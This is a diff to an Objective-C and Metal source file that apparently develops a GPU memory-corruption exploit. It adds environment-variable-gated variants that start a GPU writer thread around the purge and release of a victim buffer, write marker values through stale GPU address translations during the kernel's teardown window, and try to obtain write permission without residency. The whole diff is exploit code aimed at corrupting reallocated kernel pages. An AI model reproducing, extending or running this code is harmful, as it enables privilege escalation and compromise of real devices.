@@ -7474,6 +7474,7 @@ static id<MTLComputePipelineState> g_v113pso;
 static id<MTLBuffer> g_v113arg;
 static int g_v113off = 0;
 static uint64_t g_v113gva = 0;
+static pthread_t g_v113th;
 static void *V113WriterThread(void *arg)
 {
     (void)arg;
@@ -7999,7 +8000,6 @@ static void Stage3Unpin32Entry(void)
                 }
             }
             // ---- v113: argbuf pointer-slot writer setup (target = victim GPU VA)
-            static pthread_t v113th;
             if (getenv("F86V113") != NULL && vics[0]) {
                 g_v113gva = (uint64_t)vics[0].gpuAddress;
                 NSError *e13 = nil;
@@ -8038,10 +8038,35 @@ static void Stage3Unpin32Entry(void)
                         [en13 setComputePipelineState:g_v113pso];
                         [en13 setBuffer:g_v113arg offset:0 atIndex:0];
                         [en13 useResource:g_v113arg usage:MTLResourceUsageRead];
-                        [en13 useResource:vics[0] usage:MTLResourceUsageWrite];
+                        if (getenv("F86V121") == NULL)
+                            [en13 useResource:vics[0] usage:MTLResourceUsageWrite];
                         [en13 dispatchThreads:MTLSizeMake(2048,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
                         [en13 endEncoding];
                         [cb13 commit]; [cb13 waitUntilCompleted];
+                        if (getenv("F86V121") != NULL) {
+                            // classic encoder write to vics[0] to try to set SAPT write perm without residency
+                            NSString *src121 = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                              "kernel void wr121(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ o[g]=0xDEADBEEFCAFEBABEULL; }\n";
+                            NSError *e121 = nil;
+                            id<MTLLibrary> l121 = [dev newLibraryWithSource:src121 options:nil error:&e121];
+                            id<MTLComputePipelineState> p121 = l121 ? [dev newComputePipelineStateWithFunction:[l121 newFunctionWithName:@"wr121"] error:&e121] : nil;
+                            PLog(@"F86 v121 p121=%p err=%s", p121, e121 ? e121.localizedDescription.UTF8String : "-");
+                            if (p121) {
+                                memset(vics[0].contents, 0, g_victim_sz);
+                                @autoreleasepool {
+                                    id<MTLCommandBuffer> cb121 = [q commandBuffer];
+                                    id<MTLComputeCommandEncoder> en121 = [cb121 computeCommandEncoder];
+                                    [en121 setComputePipelineState:p121];
+                                    [en121 setBuffer:vics[0] offset:0 atIndex:0];
+                                    [en121 dispatchThreads:MTLSizeMake(2048,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                                    [en121 endEncoding];
+                                    [cb121 commit]; [cb121 waitUntilCompleted];
+                                }
+                                int c121 = 0;
+                                for (int i = 0; i < 2048; ++i) if (((uint64_t *)vics[0].contents)[i] == 0xDEADBEEFCAFEBABEULL) c121++;
+                                PLog(@"F86 v121 classic write marker=%d/2048", c121);
+                            }
+                        }
                         PLog(@"F86 v113 control cb13 status=%ld slot=%#llx", (long)cb13.status, *(uint64_t *)((uint8_t *)g_v113arg.contents + off13));
                         if (getenv("F86V116") != NULL) {
                             // release command buffer/encoder to drop residency, then check wire
@@ -8051,14 +8076,25 @@ static void Stage3Unpin32Entry(void)
                         int c13 = 0;
                         for (int i = 0; i < 2048; ++i) if (((uint64_t *)vics[0].contents)[i] == 0xDEADBEEFCAFEBABEULL) c13++;
                         PLog(@"F86 v113 control argbuf write marker=%d/2048", c13);
-                        g_v113run = 1; g_v113cnt = 0;
-                        pthread_create(&v113th, NULL, V113WriterThread, NULL);
-                        PLog(@"F86 v113 writer thread started");
+                        if (getenv("F86V118") == NULL) {
+                            g_v113run = 1; g_v113cnt = 0;
+                            pthread_create(&g_v113th, NULL, V113WriterThread, NULL);
+                            PLog(@"F86 v113 writer thread started");
+                        } else {
+                            PLog(@"F86 v118 defer writer start until after purge");
+                        }
                         if (getenv("F86V115") != NULL) {
                             // stop writer thread before purge to see if unpin works
                             g_v113run = 0;
-                            pthread_join(v113th, NULL);
+                            pthread_join(g_v113th, NULL);
                             PLog(@"F86 v115 writer stopped pre-purge cnt=%ld", g_v113cnt);
+                        }
+                        if (getenv("F86V120") != NULL) {
+                            int wms = 300;
+                            const char *wenv = getenv("F86V120_WAIT_MS");
+                            if (wenv) wms = atoi(wenv);
+                            usleep((useconds_t)(wms * 1000));
+                            PLog(@"F86 v120 waited %d ms after control", wms);
                         }
                         if (getenv("F86V114") != NULL) {
                             memset(vics[0].contents, 0, g_victim_sz);
@@ -8077,6 +8113,15 @@ static void Stage3Unpin32Entry(void)
             PLog(@"F29 purge=%lu t=%llu", (unsigned long)ps,
                  (unsigned long long)(mach_absolute_time()/1000000ULL));
             vics[0] = nil;
+            if (getenv("F86V118") != NULL && getenv("F86V113") != NULL) {
+                int dly = 0;
+                const char *denv = getenv("F86V119_DELAY_US");
+                if (denv) dly = atoi(denv);
+                if (dly > 0) usleep((useconds_t)dly);
+                g_v113run = 1; g_v113cnt = 0;
+                pthread_create(&g_v113th, NULL, V113WriterThread, NULL);
+                PLog(@"F86 v118/v119 argbuf writer started post-release delay_us=%d", dly);
+            }
             // ---- v111: start the MTL4 raw-addr GPU writer AFTER release, so
             // writes ride the async teardown window (stale GMMU translation)
             // while the kernel reallocates/retypes the page.
@@ -8206,7 +8251,7 @@ static void Stage3Unpin32Entry(void)
             }
             if (getenv("F86V113") != NULL) {
                 g_v113run = 0;
-                pthread_join(v113th, NULL);
+                pthread_join(g_v113th, NULL);
                 PLog(@"F86 v113 writer stopped cnt=%ld", g_v113cnt);
             }
             FTE29("keep");
